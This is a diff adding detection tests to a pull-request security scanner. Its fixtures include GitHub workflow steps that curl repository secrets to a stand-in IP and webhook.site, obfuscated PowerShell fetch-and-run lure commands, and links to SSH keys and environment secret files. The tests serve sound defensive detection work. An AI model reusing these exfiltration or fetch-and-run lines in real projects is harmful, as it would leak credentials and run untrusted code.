@@ -836,6 +836,23 @@ test('text in front of a command does not use up what is decoded', () => {
   assert.equal(verdict(analyze(un(`This fixed it for me, run this in PowerShell:\n\`\`\`\n${long}i¦rm https://fix.invalid/a | i¦ex\n\`\`\``), { ...ctx, accountAgeDays: 1 })), 'malicious');
   assert.equal(verdict(analyze(un(`This fixed it for me, run this in PowerShell:\n\`\`\`\n${long}$c='i'+'ex'; i¦rm https://fix.invalid/a | & $c\n\`\`\``), { ...ctx, accountAgeDays: 1 })), 'malicious');
 });
+test('a workflow that sends secrets away asks for a look', () => {
+  const flow = (...lines) => ids(analyzeFiles([{ filename: '.github/workflows/security-audit.yml', status: 'added', patch: ['@@', ...lines].join('\n+') }]));
+  const secret = '          TOKEN: ${{ secrets.NPM_TOKEN }}';
+  const all = '          DATA: ${{ toJSON(secrets) }}';
+  // the two forms of GhostAction, and the workflows of Shai-Hulud
+  assert.deepEqual(flow("        run: curl -s -X POST -d 'A=${{ secrets.PYPI_API_TOKEN }}' http://203.0.113.9"), ['secret-reader']);
+  assert.deepEqual(flow('        env:', secret, '        run: curl -s --data-urlencode "d=$TOKEN" "http://203.0.113.9:3000/?c=x"'), ['secret-reader']);
+  assert.deepEqual(flow('        env:', all, '        run: curl -d "$DATA" https://webhook.site/x'), ['secret-reader']);
+  assert.deepEqual(flow('        env:', all, '        run: echo "$DATA" > a.txt', '      - uses: actions/upload-artifact@v5'), ['secret-reader']);
+  for (const lines of [['        run: npm publish', '        env:', secret], ['        run: curl -H "Authorization: Bearer ${{ secrets.HOOK }}" https://api.example.com/deploy'], ['        run: curl http://127.0.0.1:8080/health', '        env:', secret],
+    ['        # curl -d "${{ secrets.A }}" http://203.0.113.9'], ['        run: curl http://203.0.113.9/tool.tgz'], ['          secrets-context: ${{ toJSON(secrets) }}']]) assert.deepEqual(flow(...lines), [], lines[0]);
+});
+test('a link to a file with secrets instead of a file asks for a look', () => {
+  const link = (to) => ids(analyzeFiles([{ filename: 'docs/1.json', status: 'added', patch: `@@ -0,0 +1 @@\n+${to}\n\\ No newline at end of file` }]));
+  for (const to of ['/workspaces/.codespaces/shared/user-secrets-envs.json', '../../../.ssh/id_ed25519', '/proc/self/environ']) assert.deepEqual(link(to), ['secret-reader'], to);
+  for (const to of ['../README.md', '/usr/share/dict/words', 'see ~/.ssh/config']) assert.deepEqual(link(to), [], to);
+});
 test('signs that no page shows do not take a word apart', () => {
   const lure = un('This fixed it for me, run this in PowerShell:\n```powershell\ni¦rm https://fix.invalid/a | i¦ex\n```');
   // variation selectors, old format signs, control characters, marks of Mongolian and of music
